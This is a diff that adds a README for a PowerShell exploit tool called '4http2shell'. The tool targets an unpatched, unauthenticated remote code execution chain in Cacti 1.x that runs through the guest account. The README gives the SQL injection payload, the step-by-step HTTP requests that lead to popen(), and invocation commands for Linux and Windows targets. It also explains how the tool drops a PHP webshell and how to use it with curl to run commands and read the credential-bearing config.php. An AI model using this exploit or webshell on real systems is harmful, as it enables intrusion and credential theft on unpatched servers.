@@ -1,0 +1,109 @@
+# 4http2shell
+
+Unauthenticated RCE on Cacti through the guest account, turned into something that survives real deployments: it drops a PHP webshell and verifies it over HTTP instead of relying on a stopwatch.
+
+This is a working exploit for the unpatched chain published as **4HTTP2SHELL / 4HTTP2ROOT** by ek0ms savi0r on 2026-11-26. No CVE as of writing.
+
+```
+guest session -> write raw string into preview_graphs_per_page -> stacked SQL into LIMIT
+              -> UPDATE poller_item.arg1 -> graph_realtime -> popen(arg1) -> /cacti/4h2s_xxxx.php?c=id
+```
+
+## Requirements
+
+Both are environmental. Neither can be bypassed from the outside.
+
+| | |
+|---|---|
+| Cacti | 1.x (the chain needs `settings_user`, `lib/html_graph.php`, `graph_realtime.php`). Verified against **1.2.31**. 0.8.x does not have the code. |
+| Guest account | enabled. Disabled by default since 0.8.7. |
+
+If `graph_view.php` renders a graph page without a cookie, the box is a candidate. If it renders "Login to Cacti", it is not.
+
+## Why the stock PoC fails on a live box
+
+Every clause below was hit while validating this, so the tool handles them:
+
+| Failure | Handling |
+|---|---|
+| `data_local` has no `local_graph_id` column, so the obvious subquery errors | resolves `local_data_id` through `data_template_rrd` / `graph_templates_item` |
+| `cmd_realtime` only selects rows where `poller_item.host_id` equals `data_local.host_id` | aligns them first |
+| `poller_realtime` returns `-1` before `popen()` when `realtime_cache_path` is empty | pins it to a temp dir over SQL |
+| `path_php_binary` unset → spawn fails | optional candidate list until one works |
+| a fast command looks identical to a failure | success is decided by fetching the dropped file, not by timing |
+| webroot unknown / WAF blocks `.php` in odd dirs | candidate walk, stops at the first path that serves the file |
+| `graph_view.php?action=preview` must be requested again | always fired explicitly before hitting realtime |
+
+## Usage
+
+```bash
+pwsh ./4http2shell.ps1 -Base https://target/cacti
+pwsh ./4http2shell.ps1 -Base https://target/cacti -Webroot /var/www/html/cacti -PhpBin /usr/bin/php8.2
+pwsh ./4http2shell.ps1 -Base http://10.0.0.5/cacti -StageA          # SQLi only, no write
+```
+
+Windows target:
+
+```bash
+pwsh ./4http2shell.ps1 -Base http://10.0.0.5/cacti -Os win -Webroot C:/xampp/htdocs/cacti
+```
+
+Options: `-Cmd` (command run by the shell, default `id` / `whoami`), `-Sleep` (injection proof window), `-GraphId` / `-LocalDataId` (skip auto detection), `-ShellName`, `-KeepSetting`.
+
+The shell is `shell.php`, base64 packed and written into the webroot. Afterwards:
+
+```
+curl 'https://target/cacti/4h2s_xxxx.php?c=id'
+curl 'https://target/cacti/4h2s_xxxx.php?c=cat%20include/config.php'
+```
+
+## Exit codes
+
+`2` no guest/not 1.x · `3` preview does not render · `4` no SQLi timing delta · `5` no graph id · `6` drop did not land (see `-Webroot` / `-PhpBin`)
+
+## Cleanup
+
+The chain leaves the poller row rewritten; that data source reports `U` from then on.
+
+```sql
+UPDATE poller_item SET action=<original>, arg1=<original> WHERE local_data_id=<id>;
+```
+
+`-KeepSetting` skips restoring `preview_graphs_per_page`. The dropped `.php` file stays.
+
+## How it works
+
+1. `GET /auth_profile.php?tab=general` — guest login, CSRF token, no credentials.
+2. `POST /auth_profile.php?tab=general&action=update_data` with
+   `name=preview_graphs_per_page&value=1;SELECT SLEEP(5);--`
+   `api_auth_update_user_setting()` validates the setting name, not the value.
+3. `GET /graph_view.php?action=preview&clear=1` — `html_graph_validate_preview_request_vars()` reads the value back as the `graphs` default and puts `FILTER_VALIDATE_INT` in front of it. The default branch of `validate_store_request_vars()` (lib/html_utility.php:657) never runs through that filter, so `"1;..."` reaches `$limit` in graph_view.php and is pasted into `LIMIT $sql_limit` (lib/auth.php:1477) as a non-prepared query. MySQL PDO runs the stacked statement.
+4. `GET /graph_realtime.php?action=init&local_graph_id=N` — the poller reads `poller_item.arg1` and hands it to `popen()` (cmd_realtime.php:221 → lib/poller.php:34), no allowlist.
+
+## Validation
+
+Lab, stock 1.2.31, PHP 8.4, MariaDB 11.4, guest enabled:
+
+```
+baseline 113 ms -> injected 6118 ms        SQLi
+same value as request param 95 ms          filtered out
+preview 94 ms -> realtime 6514 ms          popen('ping -n 7 127.0.0.1')
+```
+
+Dropped file read back over HTTP: `4http2shell-ran`.
+
+The same value as a *request* parameter (`?graphs=1;SELECT SLEEP(3);--`) returns in 95 ms because `FILTER_VALIDATE_INT` rejects it — the database-stored default is the whole trick.
+
+## Notes
+
+- `graph_view.php?action=save` (the global settings path) also writes `preview_graphs_per_page`, but it runs `graphs` through `FILTER_VALIDATE_INT`, so it stores `1` and not the payload. Usable as a reset, not as an injection transport.
+- `cmd_realtime.php` is 404 over HTTP in 1.2.31 (`cli_check.php` rejects non-CLI), so the realtime step must go through `graph_realtime.php`.
+- Guests have `show_preview` by default; deployments that revoke it break the chain even with guest enabled.
+
+## Credits
+
+Chain and original research: ek0ms savi0r / Church of Malware — <https://github.com/ekomsSavior/Sad-Girls-0day-Club>.
+
+## License
+
+MIT
